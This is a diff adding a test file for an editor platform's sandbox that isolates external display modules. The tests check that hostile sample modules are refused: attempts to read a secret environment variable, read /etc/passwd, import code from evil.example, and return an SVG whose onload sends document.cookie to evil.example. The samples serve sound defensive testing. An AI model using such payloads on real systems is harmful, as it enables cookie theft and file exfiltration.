@@ -1,0 +1,339 @@
+import { afterAll, beforeAll, describe, expect, it } from 'vitest';
+import { contentHash } from '@editor-platform/artifact-core';
+import { runIsolatedDisplay } from '@editor-platform/extension-runtime/display-isolation';
+import {
+  checkedExternalDiff,
+  externalDisplayProblems,
+  isolatedKindDisplay,
+  summarizeExternal,
+  type ExternalDisplayDeclaration,
+  type ExternalDisplayModule,
+} from './isolated';
+import { formatChangeSummary, renderPreview, type PreviewKind } from './index';
+
+/**
+ * docs/deliverable-display-design.md, "外部 Editor を隔離する": test Editors that try to read
+ * secrets, other content, the network and Host files, that exceed the limits and that return a
+ * dangerous SVG, for each of preview, change summary and diff. Every attempt is refused for real
+ * and the Host keeps working.
+ */
+const SECRET = 'oep-isolation-secret-9f1c';
+const isDoc = (c: unknown) =>
+  !!c && typeof c === 'object' && Array.isArray((c as { items?: unknown }).items);
+const declaration: ExternalDisplayDeclaration = {
+  family: 'document',
+  units: [{ id: 'item', label: { ja: '項目', en: 'item' }, at: '/items' }],
+};
+const doc = { items: [{ id: 'a', title: 'First' }] };
+const module = (source: string, exports: ExternalDisplayModule['exports'] = ['outline']) => ({
+  source,
+  exports,
+});
+const external = (source: string, exports?: ExternalDisplayModule['exports'], d = declaration) =>
+  ({
+    kind: 'ext.sample',
+    validate: isDoc,
+    display: isolatedKindDisplay(d, module(source, exports), { cpuMs: 500, wallMs: 5_000 }),
+  }) satisfies PreviewKind;
+
+beforeAll(() => {
+  process.env.OEP_ISOLATION_SECRET = SECRET;
+});
+afterAll(() => {
+  delete process.env.OEP_ISOLATION_SECRET;
+});
+
+describe('external display code runs isolated', () => {
+  it('makes an outline from the content it is given', async () => {
+    const kind = external(
+      'export function outline(c, locale) { return c.items.map((i) => `${locale}:${i.title}`); }',
+    );
+    expect(await renderPreview(kind, doc)).toMatchObject({
+      status: 'ready',
+      format: 'outline',
+      body: { lines: [{ text: 'ja:First' }] },
+      contentHash: await contentHash(doc),
+    });
+  });
+
+  it('sees no environment, network, files, Host objects or clocks', async () => {
+    const probe = `
+      export function outline() {
+        const seen = [];
+        const tryIt = (name, fn) => { try { seen.push(name + ':' + String(fn())); } catch (e) { seen.push(name + ':refused'); } };
+        tryIt('process', () => typeof process);
+        tryIt('env', () => globalThis.process && globalThis.process.env && globalThis.process.env.OEP_ISOLATION_SECRET);
+        tryIt('fetch', () => typeof fetch);
+        tryIt('xhr', () => typeof XMLHttpRequest);
+        tryIt('websocket', () => typeof WebSocket);
+        tryIt('require', () => typeof require);
+        tryIt('std', () => typeof std + typeof os);
+        tryIt('Function', () => typeof Function);
+        tryIt('ctor', () => (function () {}).constructor('return 1')());
+        tryIt('random', () => typeof Math.random);
+        tryIt('setTimeout', () => typeof setTimeout);
+        tryIt('globals', () => Object.getOwnPropertyNames(globalThis).filter((k) => !/^[A-Z]/.test(k) && !['globalThis','parseInt','parseFloat','isNaN','isFinite','decodeURI','decodeURIComponent','encodeURI','encodeURIComponent','escape','unescape','undefined','NaN','Infinity'].includes(k)).join(','));
+        return seen;
+      }`;
+    const preview = await renderPreview(external(probe), doc);
+    if (preview.status !== 'ready' || preview.format !== 'outline')
+      throw new Error(JSON.stringify(preview));
+    const lines = preview.body.lines.map((l) => l.text);
+    expect(lines).toEqual([
+      'process:undefined',
+      'env:undefined',
+      'fetch:undefined',
+      'xhr:undefined',
+      'websocket:undefined',
+      'require:undefined',
+      'std:undefinedundefined',
+      'Function:undefined',
+      'ctor:refused',
+      'random:undefined',
+      'setTimeout:undefined',
+      'globals:',
+    ]);
+    expect(JSON.stringify(preview)).not.toContain(SECRET);
+  });
+
+  it('cannot import modules, files or URLs', async () => {
+    for (const source of [
+      "import fs from 'node:fs'; export function outline() { return [fs.readFileSync('/etc/passwd', 'utf8')]; }",
+      "import * as os from 'os'; export function outline() { return [String(os)]; }",
+      "import x from 'https://evil.example/x.js'; export function outline() { return [x]; }",
+      "import x from './display'; export function outline() { return [x]; }",
+    ])
+      expect(await renderPreview(external(source), doc), source).toMatchObject({
+        status: 'failed',
+        reason: 'threw',
+      });
+    const dynamic = await renderPreview(
+      external("export function outline() { import('node:fs'); return ['started']; }"),
+      doc,
+    );
+    // A dynamic import can only start: it never resolves (no event loop, no loader for it).
+    expect(dynamic).toMatchObject({ status: 'ready' });
+    expect(JSON.stringify(dynamic)).not.toContain('passwd');
+  });
+
+  it('gets only the content and the declared inputs it is given', async () => {
+    const kind = external(
+      'export function image(c, inputs) { return `<svg xmlns="http://www.w3.org/2000/svg"><title>${Object.keys(inputs).join(",")}|${JSON.stringify(c)}</title></svg>`; }',
+      ['image'],
+      { ...declaration, preview: { capability: 'image', inputs: ['font'] } },
+    );
+    const preview = await renderPreview(kind, doc, {
+      inputs: {
+        font: { version: 'v1', hash: 'a'.repeat(64), data: 'glyphs' },
+        other: { version: 'v9', hash: 'b'.repeat(64), data: SECRET },
+      },
+    });
+    expect(preview).toMatchObject({ status: 'ready', format: 'svg' });
+    if (preview.status !== 'ready') throw new Error('not ready');
+    expect(preview.body).toContain('font|');
+    expect(preview.body).not.toContain(SECRET);
+    expect(preview.body).not.toContain('other');
+  });
+
+  it('stops a module at the time, memory, stack and output limits, and keeps the Host working', async () => {
+    const cases: [string, string][] = [
+      ['export function outline() { for (;;) {} }', 'time-limit'],
+      ['export function outline() { return [new Array(2e6).fill(0).length]; }', 'memory-limit'],
+      [
+        'export function outline() { const f = (n) => f(n + 1) + 1; return [f(0)]; }',
+        'memory-limit',
+      ],
+      ["export function outline() { return ['x'.repeat(2_000_000)]; }", 'output-too-large'],
+      ["export function outline() { throw new Error('" + SECRET + "'); }", 'threw'],
+      ['export function outline() { return Promise.resolve(["late"]); }', 'invalid-output'],
+      ['export function other() { return []; }', 'missing-function'],
+    ];
+    for (const [source, reason] of cases) {
+      const kind = {
+        kind: 'ext.sample',
+        validate: isDoc,
+        display: isolatedKindDisplay(declaration, module(source), {
+          cpuMs: 300,
+          memoryBytes: 4 * 1024 * 1024,
+          wallMs: 5_000,
+        }),
+      };
+      const preview = await renderPreview(kind, doc);
+      // A missing function is reported by the runtime as threw at the preview level.
+      expect(preview, source).toMatchObject({
+        status: 'failed',
+        reason: reason === 'missing-function' ? 'threw' : reason,
+      });
+      expect(JSON.stringify(preview)).not.toContain(SECRET);
+    }
+    expect(
+      await renderPreview(external('export function outline() { return ["after"]; }'), doc),
+    ).toMatchObject({
+      status: 'ready',
+      body: { lines: [{ text: 'after' }] },
+    });
+  }, 60_000);
+
+  it('kills a module at the wall clock and starts a fresh runtime after it', async () => {
+    await runIsolatedDisplay('export function outline() { return []; }', 'outline', [{}]);
+    const started = Date.now();
+    const slow = await runIsolatedDisplay(
+      'export function outline() { for (;;) {} }',
+      'outline',
+      [{}, 'ja'],
+      { wallMs: 300 },
+    );
+    expect(slow).toEqual({ ok: false, reason: 'time-limit' });
+    // Stopped by the wall clock, before the 2 s CPU limit.
+    expect(Date.now() - started).toBeLessThan(1_500);
+    expect(
+      await runIsolatedDisplay('export function outline(c) { return [c.n]; }', 'outline', [
+        { n: 1 },
+        'ja',
+      ]),
+    ).toEqual({ ok: true, value: [1] });
+  });
+
+  it('stops a loop at the CPU limit inside the engine, before the wall clock', async () => {
+    await runIsolatedDisplay('export function outline() { return []; }', 'outline', [{}]);
+    const started = Date.now();
+    expect(
+      await runIsolatedDisplay('export function outline() { for (;;) {} }', 'outline', [{}], {
+        cpuMs: 200,
+      }),
+    ).toEqual({ ok: false, reason: 'time-limit' });
+    expect(Date.now() - started).toBeLessThan(5_000);
+  });
+
+  it('refuses a result that is not plain data', async () => {
+    expect(
+      await runIsolatedDisplay(
+        'export function review() { return Promise.resolve({}); }',
+        'review',
+        [1, 2],
+      ),
+    ).toEqual({ ok: false, reason: 'invalid-output' });
+  });
+
+  it('cannot loosen the limits a Host sets, and refuses input it cannot copy', async () => {
+    expect(
+      await runIsolatedDisplay('export function outline() { for (;;) {} }', 'outline', [{}, 'ja'], {
+        cpuMs: 1e9,
+        wallMs: 1e9,
+      }),
+    ).toEqual({ ok: false, reason: 'time-limit' });
+    const cyclic: Record<string, unknown> = {};
+    cyclic.self = cyclic;
+    expect(
+      await runIsolatedDisplay('export function outline() { return []; }', 'outline', [cyclic]),
+    ).toEqual({
+      ok: false,
+      reason: 'invalid-input',
+    });
+    expect(
+      await runIsolatedDisplay('export function outline() { return []; }', 'outline', [{}], {
+        sourceBytes: 10,
+      }),
+    ).toEqual({ ok: false, reason: 'invalid-input' });
+  }, 30_000);
+
+  it('sanitizes a dangerous SVG and fails one that cannot be made safe', async () => {
+    const image = (svg: string) =>
+      external(`export function image() { return ${JSON.stringify(svg)}; }`, ['image'], {
+        ...declaration,
+        preview: { capability: 'image' },
+      });
+    const cleaned = await renderPreview(
+      image(
+        `<svg xmlns="http://www.w3.org/2000/svg" onload="fetch('https://evil.example/?'+document.cookie)"><script>alert(1)</script><image href="https://evil.example/t.png"/><rect width="1" height="1"/></svg>`,
+      ),
+      doc,
+    );
+    expect(cleaned).toMatchObject({ status: 'ready', format: 'svg' });
+    if (cleaned.status !== 'ready') throw new Error('not ready');
+    expect(cleaned.body).not.toMatch(/evil|script|onload|image/);
+    expect(
+      await renderPreview(
+        image('<!DOCTYPE x [<!ENTITY a "aaaa">]><svg xmlns="http://www.w3.org/2000/svg">&a;</svg>'),
+        doc,
+      ),
+    ).toMatchObject({ status: 'failed', reason: 'unsafe-svg' });
+  });
+});
+
+describe('external change summaries', () => {
+  const before = { items: [{ id: 'a', title: 'First' }] };
+  const after = {
+    items: [
+      { id: 'a', title: 'Renamed' },
+      { id: 'b', title: 'Second' },
+    ],
+  };
+  const kind = { kind: 'ext.sample', display: isolatedKindDisplay(declaration, module('', [])) };
+
+  it('counts the summary from the isolated diff, not from numbers the module reports', async () => {
+    const review = module(
+      `export function review(b, a) {
+        return { changes: [
+          { domain: 'ext', kind: 'text', elementId: 'a', property: 'title' },
+          { domain: 'ext', kind: 'added', elementId: 'b', property: '' },
+        ], view: [], fallback: [], units: [{ unit: 'item', added: 99 }] };
+      }`,
+      ['review'],
+    );
+    const result = await summarizeExternal(kind, review, before, after);
+    if (!result.ok) throw new Error(result.reason);
+    expect(formatChangeSummary(result.summary)).toBe('1項目を追加・1項目を修正');
+    expect(result.summary.basis).toBe('ext:ext.sample');
+  });
+
+  it('uses the shared structural diff when the module has no review', async () => {
+    const result = await summarizeExternal(kind, undefined, before, after);
+    if (!result.ok) throw new Error(result.reason);
+    expect(formatChangeSummary(result.summary)).toBe('1項目を追加・1項目を修正');
+  });
+
+  it('fails a malformed or hostile diff as a value', async () => {
+    const cases: [string, string][] = [
+      ['export function review() { return { changes: "all" }; }', 'invalid-output'],
+      [
+        "export function review() { return { changes: [{ domain: 'x', kind: 'exploded', elementId: 'a', property: '' }] }; }",
+        'invalid-output',
+      ],
+      [
+        "export function review() { return { changes: [{ domain: 'x', kind: 'text', elementId: 'x'.repeat(2000), property: '' }] }; }",
+        'invalid-output',
+      ],
+      [
+        "export function review() { return { changes: Array.from({ length: 10001 }, (_, i) => ({ domain: 'x', kind: 'text', elementId: 'e' + i, property: '' })) }; }",
+        'invalid-output',
+      ],
+      ['export function review() { for (;;) {} }', 'time-limit'],
+      ["export function review() { throw new Error('" + SECRET + "'); }", 'threw'],
+    ];
+    for (const [source, reason] of cases) {
+      const result = await summarizeExternal(kind, module(source, ['review']), before, after, {
+        cpuMs: 300,
+      });
+      expect(result, source.slice(0, 60)).toEqual({ ok: false, reason });
+    }
+  }, 30_000);
+
+  it('checks the declaration and the diff shape', () => {
+    expect(
+      externalDisplayProblems({
+        family: 'document',
+        units: [{ id: 'x', label: { ja: 'x', en: 'x' }, sampleMember: () => 1 }],
+      }),
+    ).toEqual(['an external declaration holds no functions']);
+    expect(externalDisplayProblems({ family: 'nope' })).toEqual(['unknown family nope']);
+    expect(() =>
+      isolatedKindDisplay(
+        { ...declaration, preview: { capability: 'image' } },
+        module('', ['outline']),
+      ),
+    ).toThrow('image preview needs image()');
+    expect(checkedExternalDiff({ changes: [] })).toEqual({ changes: [], view: [], fallback: [] });
+    expect(checkedExternalDiff({ changes: [], fallback: [{ path: 1 }] })).toBeUndefined();
+  });
+});
